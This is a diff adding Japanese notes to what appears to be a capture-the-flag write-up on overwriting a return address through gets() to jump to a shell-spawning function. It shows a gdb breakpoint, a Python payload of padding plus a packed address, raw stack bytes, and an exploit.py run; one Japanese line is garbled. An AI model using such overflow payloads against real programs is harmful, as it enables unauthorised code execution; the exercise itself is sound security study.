@@ -1,6 +1,20 @@
 
 
 # リターンアドレスの書き換え
+gets()を介して、リターンアドレスを書き換える問題。
+シェルを呼び出す関数が定義されているので、リターンアドレスをその関数にしたい。
+
+gdbでgets()を呼び出すところで一旦ブレイクさせるため、
+main+167にブレイクポイントを設定する。
+
+```
+(gdb) b *main+167
+```
+
+```abcdefghijklmnopqrstuvwxyz0123456789```を標準入力して、何杯止
+
+$( python -c "print 'A'*24 + '\x67\x07\x40\x00\x00\x00\x00\x00'")
+AAAAAAAAAAAAAAAAAAAAAAAA\x90\xc1\xd0\xb7*\x7f\x00\x00P\xa8\xfa\x96\xfe\x7f\x00\x00\xb7\x11@\x00\x00\x00\x00\x00
 
 ```
 └─$ python3 exploit.py 
